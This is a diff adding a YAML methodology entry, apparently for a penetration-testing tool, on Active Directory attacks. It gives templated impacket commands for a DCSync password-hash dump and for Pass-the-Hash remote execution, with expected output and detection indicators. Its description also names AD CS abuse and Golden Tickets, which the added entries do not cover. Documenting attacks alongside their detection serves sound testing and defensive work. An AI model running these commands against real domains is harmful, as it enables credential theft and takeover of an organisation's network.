@@ -1,0 +1,55 @@
+id: ad-attacks
+title: Active Directory Lateral Movement & Dominance
+category: ad
+description: Methodology for Active Directory post-foothold attacks. Covers DCSync NTDS password dumping, Pass-the-Hash, AD CS certificate template abuse, and Golden Tickets.
+triggers:
+  ports:
+    - 88
+    - 389
+    - 445
+tags:
+  - active-directory
+  - dcsync
+  - pass-the-hash
+  - adcs
+  - kerberos
+techniques:
+  - id: ad-dcsync-dump
+    title: DCSync Domain NTDS Password Hash Extraction
+    phase: privesc
+    purpose: Impersonate a Domain Controller using DS-Replication permissions to dump all user NTLM hashes directly from Active Directory.
+    commands:
+      - cmd: impacket-secretsdump '{{DOMAIN|corp.local}}/{{USERNAME}}:{{PASSWORD}}@{{TARGET}}' -just-dc-ntlm
+    expectedOutput:
+      - 'Administrator:500:aad3b435...:31d6cfe0d16ae931b73c59d7e0c089c0:::'
+      - 'krbtgt:502:aad3b435...:284d728d84a7e91...:::'
+    commonMistakes:
+      - User must have `Replicating Directory Changes` rights (Domain Admins, Enterprise Admins, or delegated sync accounts).
+    why: With replication rights, DCSync asks a DC to replicate secrets (via DRSUAPI), extracting NTDS hashes without touching disk.
+    detection: DRSUAPI GetNCChanges replication from a non-DC host — one of the strongest AD compromise indicators (4662 on the directory object).
+    references:
+      - https://wadcoms.github.io/
+    tags:
+      - ad
+      - dcsync
+      - credential-theft
+  - id: ad-pass-the-hash
+    title: Pass-the-Hash Remote Command Execution
+    phase: privesc
+    purpose: Execute commands on any domain host using an extracted NTLM password hash without cracking the cleartext password.
+    commands:
+      - cmd: impacket-wmiexec -hashes ':{{HASH}}' '{{DOMAIN|corp.local}}/{{USERNAME|Administrator}}@{{TARGET}}'
+    expectedOutput:
+      - '[*] SMBv2.1 dialect used'
+      - '[*] Authenticating as {{DOMAIN}}\Administrator...'
+      - C:\Windows\system32>
+    commonMistakes:
+      - 'Passing the LM hash; place a colon before the 32-character NTLM hash: `-hashes :31d6cfe...`.'
+    why: NTLM authentication proves knowledge of the hash, not the plaintext, so a stolen NT hash authenticates directly.
+    detection: NTLM logons (4624 type 3) with the same account from unusual hosts; mismatched logon patterns flag PtH.
+    references:
+      - https://wadcoms.github.io/
+    tags:
+      - ad
+      - lateral-movement
+      - pth
